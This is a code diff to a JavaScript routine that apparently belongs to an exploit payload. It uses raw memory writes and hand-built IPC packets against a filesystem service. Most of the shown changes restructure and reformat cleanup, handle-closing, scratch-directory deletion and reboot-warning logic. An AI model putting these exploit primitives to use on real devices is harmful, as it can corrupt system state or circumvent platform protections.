+            : "User storage access was not verified.");
+        await verboseLog(formatPromotionResult(promotion, address, handles));
 
-    if (promotionOutcome.promotionRetained) {
+        if (promotionOutcome.promotionRetained) {
+            await beginCleanupLog(attemptState);
+            cleanupAttempted = true;
+            const lightCleanup = await cleanupScratchAndHandles({
+                SCRATCH_DIR: scratch.SCRATCH_DIR,
+                auxiliaryStorageHandle: handles.auxiliaryStorageHandle,
+                candidateCacheNeedsRetirement: false,
+                candidateCacheRetired: false,
+                candidateHandle: handles.candidateHandle,
+                retainedEndpointActive: true,
+                domainSession: handles.domainSession,
+                keepDomainSessionOpen: true,
+                extentTriggerHandle: handles.extentTriggerHandle,
+                extraStorages: handles.extraStorages,
+                pinHandle: handles.pinHandle,
+                rootClones: handles.rootClones,
+                rootSession: handles.rootSession,
+                saveClones: handles.saveClones,
+                savedHandle: handles.savedHandle,
+                storageHandle: handles.storageHandle,
+                temporaryHandle: 0,
+                triggerHandle: handles.triggerHandle,
+                workerStateSafe: promotion.workerStateSafe,
+                dirtyFileSize: config.DIRTY_FILE_SIZE,
+                dirtyFilePath: scratch.dirtyFilePath
+            });
+
+            attemptState.promotionRetained = true;
+            attemptState.retainedEndpointActive = true;
+            attemptState.workersQuiesced = promotion.workerStateSafe === true;
+            attemptState.lightCleanupVerified = Boolean(lightCleanup.cleanupVerified &&
+            promotionOutcome.contentFsHandleClosed !== false &&
+            promotionOutcome.contentFsDomainObjectClosed !== false);
+            attemptState.workerStateSafe = lightCleanup.workerStateSafe;
+            attemptState.primaryCleanupAttempted = lightCleanup.attempted === true;
+            attemptState.primaryCommitVerified =
+                lightCleanup.commitTransport === 0 && lightCleanup.commitResult === 0;
+            attemptState.primaryScratchCleanupVerified =
+                lightCleanup.attempted === true &&
+            lightCleanup.deleteTransport === 0 && lightCleanup.deleteResult === 0 &&
+            lightCleanup.commitTransport === 0 && lightCleanup.commitResult === 0;
+            attemptState.primaryHandlesClosed = Boolean(lightCleanup.attempted === true &&
+            lightCleanup.handlesClosed === lightCleanup.expectedHandles &&
+            (lightCleanup.closeErrors || []).length === 0);
+            attemptState.cleanupSummary =
+                "fspSrv and candidate storage intentionally retained";
+            cleanupWorkerStateSafe = lightCleanup.workerStateSafe;
+            await verboseLog(formatCleanupResult(lightCleanup,
+                                                 lightCleanup.workerStateSafe));
+            return;
+        }
+
+        // -- Phase 10: endpoint retirement and final cleanup ----------------
+
         await beginCleanupLog(attemptState);
+        cleanupWorkerStateSafe = false;
+        attemptState.workersQuiesced = false;
+
+        const retired = await retireCandidateCacheAndClose({
+            helpers, addressCopy: promotion.addressCopy || address.addressCopy,
+            candidateCacheNeedsRetirement:
+                Boolean(attemptState.candidateCacheRetirementRequired ||
+                (promotion.addressCopy || address.addressCopy)
+                    .candidateCacheNeedsRetirement),
+            candidateHandle: handles.candidateHandle,
+            rootSession: handles.rootSession,
+            retireRetainedEndpoint: promotion.retireRetainedEndpoint,
+            workerStateSafe: promotion.workerStateSafe
+        });
+
+        attemptState.workersQuiesced = retired?.workersQuiesced === true;
+        attemptState.retainedEndpointActive = Boolean(retired?.addressCopy?.retainedEndpointActive);
+
+        cleanupWorkerStateSafe = retired?.workerStateSafe === true;
+        addressCopy = retired?.addressCopy || addressCopy;
+        await verboseLog(formatRetirementResult(retired));
+        handles = {...handles, candidateHandle: retired.candidateHandle};
+
         cleanupAttempted = true;
-        const lightCleanup = await cleanupScratchAndHandles({
+
+        const cleanup = await cleanupScratchAndHandles({
             SCRATCH_DIR: scratch.SCRATCH_DIR,
             auxiliaryStorageHandle: handles.auxiliaryStorageHandle,
-            candidateCacheNeedsRetirement: false,
-            candidateCacheRetired: false,
             candidateHandle: handles.candidateHandle,
-            retainedEndpointActive: true,
+            candidateCacheNeedsRetirement:
+                Boolean(attemptState.candidateCacheRetirementRequired ||
+                retired.addressCopy.candidateCacheNeedsRetirement),
+            candidateCacheRetired: retired.candidateCacheRetired,
+            retainedEndpointActive: retired.addressCopy.retainedEndpointActive,
             domainSession: handles.domainSession,
-            keepDomainSessionOpen: true,
             extentTriggerHandle: handles.extentTriggerHandle,
             extraStorages: handles.extraStorages,
             pinHandle: handles.pinHandle,
@@ -1395,102 +1518,20 @@ async function runPayload(attemptState, runControl = null,
             storageHandle: handles.storageHandle,
             temporaryHandle: 0,
             triggerHandle: handles.triggerHandle,
-            workerStateSafe: promotion.workerStateSafe,
+            workerStateSafe: retired.workerStateSafe,
             dirtyFileSize: config.DIRTY_FILE_SIZE,
             dirtyFilePath: scratch.dirtyFilePath
         });
 
-        attemptState.promotionRetained = true;
-        attemptState.retainedEndpointActive = true;
-        attemptState.workersQuiesced = promotion.workerStateSafe === true;
-        attemptState.lightCleanupVerified = Boolean(
-            lightCleanup.cleanupVerified &&
-            promotionOutcome.contentFsHandleClosed !== false &&
-            promotionOutcome.contentFsDomainObjectClosed !== false);
-        attemptState.workerStateSafe = lightCleanup.workerStateSafe;
-        attemptState.primaryCleanupAttempted = lightCleanup.attempted === true;
-        attemptState.primaryCommitVerified =
-            lightCleanup.commitTransport === 0 && lightCleanup.commitResult === 0;
-        attemptState.primaryScratchCleanupVerified =
-            lightCleanup.attempted === true &&
-            lightCleanup.deleteTransport === 0 && lightCleanup.deleteResult === 0 &&
-            lightCleanup.commitTransport === 0 && lightCleanup.commitResult === 0;
-        attemptState.primaryHandlesClosed = Boolean(
-            lightCleanup.attempted === true &&
-            lightCleanup.handlesClosed === lightCleanup.expectedHandles &&
-            (lightCleanup.closeErrors || []).length === 0);
-        attemptState.cleanupSummary =
-            "fspSrv and candidate storage intentionally retained";
-        cleanupWorkerStateSafe = lightCleanup.workerStateSafe;
-        await verboseLog(formatCleanupResult(lightCleanup,
-            lightCleanup.workerStateSafe));
-        return;
-    }
-
-    // -- Phase 10: endpoint retirement and final cleanup ----------------
-
-    await beginCleanupLog(attemptState);
-    cleanupWorkerStateSafe = false;
-    attemptState.workersQuiesced = false;
-
-    const retired = await retireCandidateCacheAndClose({
-        helpers, addressCopy: promotion.addressCopy || address.addressCopy,
-        candidateCacheNeedsRetirement:
-            Boolean(attemptState.candidateCacheRetirementRequired ||
-                (promotion.addressCopy || address.addressCopy)
-                    .candidateCacheNeedsRetirement),
-        candidateHandle: handles.candidateHandle,
-        rootSession: handles.rootSession,
-        retireRetainedEndpoint: promotion.retireRetainedEndpoint,
-        workerStateSafe: promotion.workerStateSafe
-    });
-
-    attemptState.workersQuiesced = retired?.workersQuiesced === true;
-    attemptState.retainedEndpointActive = Boolean(
-        retired?.addressCopy?.retainedEndpointActive);
-
-    cleanupWorkerStateSafe = retired?.workerStateSafe === true;
-    addressCopy = retired?.addressCopy || addressCopy;
-    await verboseLog(formatRetirementResult(retired));
-    handles = {...handles, candidateHandle: retired.candidateHandle};
-
-    cleanupAttempted = true;
-
-    const cleanup = await cleanupScratchAndHandles({
-        SCRATCH_DIR: scratch.SCRATCH_DIR,
-        auxiliaryStorageHandle: handles.auxiliaryStorageHandle,
-        candidateHandle: handles.candidateHandle,
-        candidateCacheNeedsRetirement:
-            Boolean(attemptState.candidateCacheRetirementRequired ||
-                retired.addressCopy.candidateCacheNeedsRetirement),
-        candidateCacheRetired: retired.candidateCacheRetired,
-        retainedEndpointActive: retired.addressCopy.retainedEndpointActive,
-        domainSession: handles.domainSession,
-        extentTriggerHandle: handles.extentTriggerHandle,
-        extraStorages: handles.extraStorages,
-        pinHandle: handles.pinHandle,
-        rootClones: handles.rootClones,
-        rootSession: handles.rootSession,
-        saveClones: handles.saveClones,
-        savedHandle: handles.savedHandle,
-        storageHandle: handles.storageHandle,
-        temporaryHandle: 0,
-        triggerHandle: handles.triggerHandle,
-        workerStateSafe: retired.workerStateSafe,
-        dirtyFileSize: config.DIRTY_FILE_SIZE,
-        dirtyFilePath: scratch.dirtyFilePath
-    });
-
-    await verboseLog(formatCleanupResult(cleanup, retired.workerStateSafe));
-    recordCleanupState(attemptState, {retired, cleanup},
-        retired.workerStateSafe,
-        Boolean(retired.addressCopy?.candidateCacheNeedsRetirement));
+        await verboseLog(formatCleanupResult(cleanup, retired.workerStateSafe));
+        recordCleanupState(attemptState, {retired, cleanup},
+                           retired.workerStateSafe,
+                           Boolean(retired.addressCopy?.candidateCacheNeedsRetirement));
 
     } finally {
         if (!cleanupAttempted) {
             await stopAndCleanup({
-                reason: "Workflow exited before its planned cleanup; " +
-                    "attempting guarded cleanup.",
+                reason: "Workflow exited before its planned cleanup; " + "attempting guarded cleanup.",
                 scratch, handles, helpers, addressCopy,
                 candidateCacheNeedsRetirement:
                     Boolean(addressCopy?.candidateCacheNeedsRetirement),
@@ -1541,8 +1582,7 @@ async function performStopAndCleanup({
 
     // Delete save:/hole and close remaining handles
     const finalAddressCopy = retired.addressCopy || addressCopy || {};
-    const finalWorkerStateSafe = Boolean(
-        retired.workerStateSafe ?? workerStateSafe);
+    const finalWorkerStateSafe = Boolean(retired.workerStateSafe ?? workerStateSafe);
 
     const cleanup = await cleanupScratchAndHandles({
         SCRATCH_DIR: scratch?.SCRATCH_DIR,
@@ -1575,7 +1615,7 @@ async function performStopAndCleanup({
 }
 
 function recordCleanupState(attemptState, result, workerStateSafe,
-    candidateCacheNeedsRetirement) {
+                            candidateCacheNeedsRetirement) {
     const retired = result?.retired;
     const cleanup = result?.cleanup;
 
@@ -1596,21 +1636,17 @@ function recordCleanupState(attemptState, result, workerStateSafe,
         cleanup?.attempted === true &&
         cleanup?.deleteTransport === 0 && cleanup?.deleteResult === 0 &&
         cleanup?.commitTransport === 0 && cleanup?.commitResult === 0;
-    attemptState.primaryHandlesClosed = Boolean(
-        cleanup?.attempted === true &&
+    attemptState.primaryHandlesClosed = Boolean(cleanup?.attempted === true &&
         cleanup.handlesClosed === cleanup.expectedHandles &&
         (cleanup.closeErrors || []).length === 0);
     attemptState.endpointRetirementVerified = retirementVerified;
     attemptState.cacheRetirementVerified = cacheRetirementVerified;
     attemptState.candidateCacheRetirementRequired =
         candidateCacheNeedsRetirement;
-    attemptState.retainedEndpointActive = Boolean(
-        retired?.addressCopy?.retainedEndpointActive);
-    attemptState.workersQuiesced = Boolean(
-        retired?.workersQuiesced ?? workerStateSafe);
+    attemptState.retainedEndpointActive = Boolean(retired?.addressCopy?.retainedEndpointActive);
+    attemptState.workersQuiesced = Boolean(retired?.workersQuiesced ?? workerStateSafe);
 
-    attemptState.workerStateSafe = Boolean(
-        workerStateSafe === true &&
+    attemptState.workerStateSafe = Boolean(workerStateSafe === true &&
         retired?.workerStateSafe === true &&
         cleanup?.workerStateSafe === true);
     attemptState.cleanupVerified = Boolean(retirementVerified &&
@@ -1638,8 +1674,10 @@ function readEntryTypeChecked(handle, path) {
     write32(packet + 0x18n, 7n);
 
     const transport = Number(sendIPC(handle, packet)) >>> 0;
-    if (transport !== 0)
+
+    if (transport !== 0) {
         return {transport, result: null, type: null};
+    }
 
     const reply = cmifReply(packet);
     return {
@@ -1667,20 +1705,17 @@ async function runHoleCleanupHandler(attemptState) {
         attemptState.holeCleanupVerified = false;
         attemptState.holeCleanupDeferred = true;
         attemptState.safeToRetry = false;
-        await log("Candidate cache retirement is unverified. " +
-            "Skipped /hole cleanup; hard reboot required.");
-        await verboseLog("HOLE FALLBACK: skipped before filesystem IPC; " +
-            "the fallback save handle is left untouched until reboot.");
+        await log("Candidate cache retirement is unverified. " + "Skipped /hole cleanup; hard reboot required.");
+        await verboseLog("HOLE FALLBACK: skipped before filesystem IPC; " + "the fallback save handle is left untouched until reboot.");
         return false;
     }
 
     const handle = attemptState.holeCleanupHandle;
+
     if (!handle) {
         attemptState.holeAbsentVerified = false;
         attemptState.holeCleanupVerified = false;
-        await verboseLog(
-            "HOLE FALLBACK: no independent save handle; " +
-            "absence cannot be verified.");
+        await verboseLog("HOLE FALLBACK: no independent save handle; " + "absence cannot be verified.");
         return false;
     }
 
@@ -1694,9 +1729,7 @@ async function runHoleCleanupHandler(attemptState) {
     let absenceVerifiedByPrimary = false;
 
     try {
-        await verboseLog(
-            "HOLE FALLBACK: checking /hole on the reserved " +
-            "temporary save handle.");
+        await verboseLog("HOLE FALLBACK: checking /hole on the reserved " + "temporary save handle.");
 
         if (!attemptState.workersQuiesced) {
             reason = "workers-not-quiesced";
@@ -1714,29 +1747,36 @@ async function runHoleCleanupHandler(attemptState) {
             } else if (initial.result === NOT_FOUND) {
                 if (!attemptState.primaryCommitVerified) {
                     commit = ipcCommitChecked(handle);
+
                     if (commit.transport !== 0 || commit.result !== 0) {
                         reason = "recommit-failed";
                     } else {
                         verification = readEntryTypeChecked(handle, SCRATCH_DIR);
+
                         if (verification.transport !== 0 ||
-                            verification.result !== NOT_FOUND)
+                            verification.result !== NOT_FOUND) {
                             reason = "absence-verification-failed-after-recommit";
+                        }
                     }
                 } else {
                     verification = initial;
                 }
+
                 shouldVerify = !reason && Boolean(verification);
 
             } else if (initial.result === 0 && initial.type === 0) {
                 deletion = ipcDeleteDirectoryRecursivelyChecked(handle, SCRATCH_DIR);
+
                 if (deletion.transport !== 0 || deletion.result !== 0) {
                     reason = "delete-failed";
                 } else {
                     commit = ipcCommitChecked(handle);
-                    if (commit.transport !== 0 || commit.result !== 0)
+
+                    if (commit.transport !== 0 || commit.result !== 0) {
                         reason = "commit-failed";
-                    else
+                    } else {
                         shouldVerify = true;
+                    }
                 }
 
             } else if (initial.result === 0) {
@@ -1748,16 +1788,17 @@ async function runHoleCleanupHandler(attemptState) {
 
             if (shouldVerify && !verification) {
                 verification = readEntryTypeChecked(handle, SCRATCH_DIR);
+
                 if (verification.transport !== 0 ||
-                    verification.result !== NOT_FOUND)
+                    verification.result !== NOT_FOUND) {
                     reason = "absence-verification-failed";
+                }
             }
         }
     } catch (error) {
         reason = "handler-threw:" + String(error?.message || error);
     } finally {
-        attemptState.holeAbsentVerified = Boolean(
-            !reason &&
+        attemptState.holeAbsentVerified = Boolean(!reason &&
             (absenceVerifiedByPrimary ||
                 (shouldVerify &&
                     verification?.transport === 0 &&
@@ -1771,8 +1812,7 @@ async function runHoleCleanupHandler(attemptState) {
         attemptState.holeCleanupHandle = 0;
     }
 
-    attemptState.holeCleanupVerified = Boolean(
-        attemptState.holeAbsentVerified &&
+    attemptState.holeCleanupVerified = Boolean(attemptState.holeAbsentVerified &&
         closeResult === 0);
 
     if (!attemptState.cleanupVerified &&
@@ -1783,11 +1823,11 @@ async function runHoleCleanupHandler(attemptState) {
         attemptState.workerStateSafe) {
         attemptState.cleanupVerified = true;
         attemptState.cleanupSummary =
-            "fallback /hole cleanup verified; " +
-            "endpoint retired and all primary handles closed";
+            "fallback /hole cleanup verified; " + "endpoint retired and all primary handles closed";
     }
 
     let initialText;
+
     if (absenceVerifiedByPrimary) {
         initialText = "primary-cleanup-verified";
     } else if (initial?.transport !== 0) {
@@ -1801,6 +1841,7 @@ async function runHoleCleanupHandler(attemptState) {
     }
 
     let commitText;
+
     if (commit) {
         commitText = formatCode(commit.transport) + "/" +
             formatCode(commit.result);
@@ -1810,12 +1851,11 @@ async function runHoleCleanupHandler(attemptState) {
         commitText = "not-needed";
     }
 
-    await verboseLog(
-        "HOLE FALLBACK: initial=" + initialText +
+    await verboseLog("HOLE FALLBACK: initial=" + initialText +
         "; delete=" + (deletion
-            ? formatCode(deletion.transport) + "/" +
+        ? formatCode(deletion.transport) + "/" +
               formatCode(deletion.result)
-            : "not-needed") +
+        : "not-needed") +
         "; commit=" + commitText +
         "; fallbackIpc=" + (absenceVerifiedByPrimary ? "skipped" : "used") +
         "; absent=" + (attemptState.holeAbsentVerified ? "verified" : "no") +
